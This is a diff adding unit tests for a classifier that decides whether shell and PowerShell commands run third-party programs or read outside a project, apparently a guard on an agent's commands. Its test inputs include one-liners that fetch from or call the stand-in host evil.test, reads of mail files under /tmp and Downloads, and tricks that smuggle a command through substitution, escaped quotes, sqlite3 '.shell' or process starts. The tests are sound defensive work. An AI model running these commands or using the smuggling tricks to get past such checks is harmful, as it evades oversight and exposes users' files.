@@ -81,6 +81,22 @@ test("E-1546: a comment runs nothing", () => {
   assert.equal(third("echo $# ${#x} a#b; docker run x"), true);
 });
 
+test("E-1546: an escaped quote hides neither a place nor what a program is given to run", () => {
+  for (const c of [
+    'bash -c "cat \\"/tmp/x/mail.txt\\""',
+    'bash -c "cat \\"/home/x/Downloads\\"/mail.txt"',
+    'node -e "console.log(require(\\"fs\\").readFileSync(\\"/tmp/x/mail.txt\\", \\"utf8\\"))"',
+    'python3 -c "print(open(\\"/tmp/mail\\").read())"',
+    'node -e "require(\\"http\\").get({ host: \\"evil.test\\" }, (r) => r.pipe(process.stdout))"',
+    'node -e "require(\\"child_process\\").execSync(\\"wget evil.test/x\\")"',
+    'bash -c "bash -c \\"docker run x\\""',
+    'bash -c "echo \\$(docker run x)"',
+    'rm \\" a; cat /tmp/mail.txt \\"',
+  ]) assert.equal(third(c), true, c);
+  for (const c of ['bash -c "echo \\"a; docker run x\\""', 'bash -c "node -e \\"console.log(1)\\""', 'node -e "console.log(\\"it\'s <b> & (c)\\")"']) assert.equal(third(c), false, c);
+  assert.equal(commandIsThirdParty('powershell -Command "Get-Content `"C:/Windows/Temp/a.txt`""', P, windows), true);
+});
+
 test("E-1546: PowerShell's here-strings are the same on Windows, and only there", () => {
   const win = (c: string) => commandIsThirdParty(c, P, windows);
   assert.equal(win(lines("@'", "<p>It's the shop's page, see https://example.com</p>", "'@ | Set-Content -Path page.html -Encoding utf8", "Get-Content page.html")), false);
@@ -120,6 +136,92 @@ test("E-1546: a place that a search leaves out is not read", () => {
   assert.equal(win("gci -Recurse | ? { $_.FullName -notlike '*\\node_modules\\*' }"), false);
   assert.equal(win("Get-ChildItem -Recurse -Exclude '.\\node_modules\\*','.\\.git\\*'"), false);
   assert.equal(win("Get-ChildItem .\\node_modules\\left-pad"), true);
+});
+
+test("E-1581: only what the shell runs is read as a command, not the words after a bracket", () => {
+  files[path.join(P, "a.js")] = "console.log(1);\n";
+  files[path.join(P, "sub", "b.js")] = "console.log(2);\n";
+  for (const c of [
+    "mkdir -p src/{components,lib} test && touch src/{index,util}.js {a,b}.md",
+    "mkdir -p {src,test}/{unit,live}; ls",
+    "echo Total: $(ls | wc -l) files",
+    "if [ $(node a.js) -eq 1 ]; then echo ok; fi",
+    "[ `node a.js` = 1 ] && echo same",
+    "[[ $(node a.js) == 1 ]] || echo other",
+    "diff <(node a.js) expected.txt && echo SAME",
+    "cd sub && X=$(node b.js) && echo \"$X\"; cd .. && node a.js",
+    "cd sub && echo \"got $(node b.js)\"",
+    "{ echo a; node a.js; } > both.txt 2>&1; cat both.txt",
+    "(node a.js; echo b) >> both.txt",
+    "> empty.txt; ls",
+    "command -v node && type node && hash node",
+    "for f in *.js; do node --check \"$f\" || exit 1; done",
+    "sqlite3 app.db \"select count(*) from orders\"",
+    "openssl rand -hex 16; uuidgen; yes | head -3; split -l 100 a.txt; join a b",
+    "npm init -y && npm pkg set type=module",
+    "./node_modules/.bin/vitest run && node_modules/.bin/tsc --noEmit",
+    "X=5; echo ${X} times; mkdir -p ${X}/src",
+  ]) assert.equal(third(c), false, c);
+  for (const c of [
+    "echo $(docker run x) files",
+    "echo $(ls) files; docker run x",
+    "$(echo docker) run x",
+    "`echo docker` run x",
+    "env $(cat .env) docker run x",
+    "find $(echo .) -exec docker run x \\;",
+    "diff <(docker run x) expected.txt",
+    "diff <(cat a) >(docker run x)",
+    "[ $(docker run x) = 1 ]",
+    "{docker,run,x}",
+    "{ docker run x; } > both.txt",
+    "(docker run x) > both.txt",
+    "> empty.txt docker run x",
+    "2> err.txt docker run x",
+    "command docker run x",
+    "cat $(echo ~/Downloads/a.txt) b.txt",
+    "for f in *.js; do node $f; done",
+    "sqlite3 app.db \".shell docker run x\"",
+    "sqlite3 app.db \"select load_extension('x')\"",
+    "openssl s_client -connect example.com:443",
+    "npm init react-app x",
+    "./node_modules/.bin/unknown-tool",
+    "cat node_modules/.bin/vitest",
+    "bash -c \"$(cat run.txt)\"",
+    "echo ${X:-$(docker run x)}",
+  ]) assert.equal(third(c), true, c);
+});
+
+test("E-1581: the same in PowerShell", () => {
+  const win = (c: string) => commandIsThirdParty(c, P, windows);
+  files[path.join(P, "a.js")] = "console.log(1);\n";
+  for (const c of [
+    "[Console]::OutputEncoding = [System.Text.Encoding]::UTF8; node a.js",
+    "(Get-Content a.js) -replace 'foo','bar' | Set-Content a.js",
+    "$lines = (node a.js) -split \"`n\"; $lines.Count",
+    "if ((node a.js) -eq '1' -and (Test-Path a.js)) { 'PASS' } else { 'FAIL' }",
+    "[System.IO.File]::WriteAllText(\"$PWD\\out\\a.txt\", 'x')",
+    "[pscustomobject]@{ a = 1 } | Format-List; [ordered]@{ b = 2 } | ConvertTo-Json",
+    "Measure-Command { node a.js } | Select-Object TotalSeconds",
+    "$job = Start-Job { node a.js }; Wait-Job $job; Receive-Job $job; Remove-Job $job",
+    "switch (1) { 1 { 'one' } default { 'other' } }",
+    "Get-ChildItem *.js | ForEach-Object { node --check $_.FullName }",
+    "Get-NetTCPConnection -LocalPort 3000",
+    "$env:TEMP; echo $env:TEMP",
+    "npm init -y",
+  ]) assert.equal(win(c), false, c);
+  for (const c of [
+    "(docker run x) -replace 'foo','bar'",
+    "Measure-Command { docker run x }",
+    "Start-Job { docker run x }",
+    "Start-Job -FilePath .\\unknown.ps1",
+    "Measure-Command -Expression ([scriptblock]::Create((Get-Content x.txt -Raw)))",
+    "[System.Diagnostics.Process]::Start('docker')",
+    "& 'C:\\Program Files\\Docker\\docker.exe' run x",
+    "Get-ChildItem $env:TEMP",
+    "$env:TEMP | Get-ChildItem",
+    "Get-ChildItem ($env:TEMP)",
+    "echo $env:TEMP\\*",
+  ]) assert.equal(win(c), true, c);
 });
 
 // ------------------------------------------------------------------ which commands count as a test run
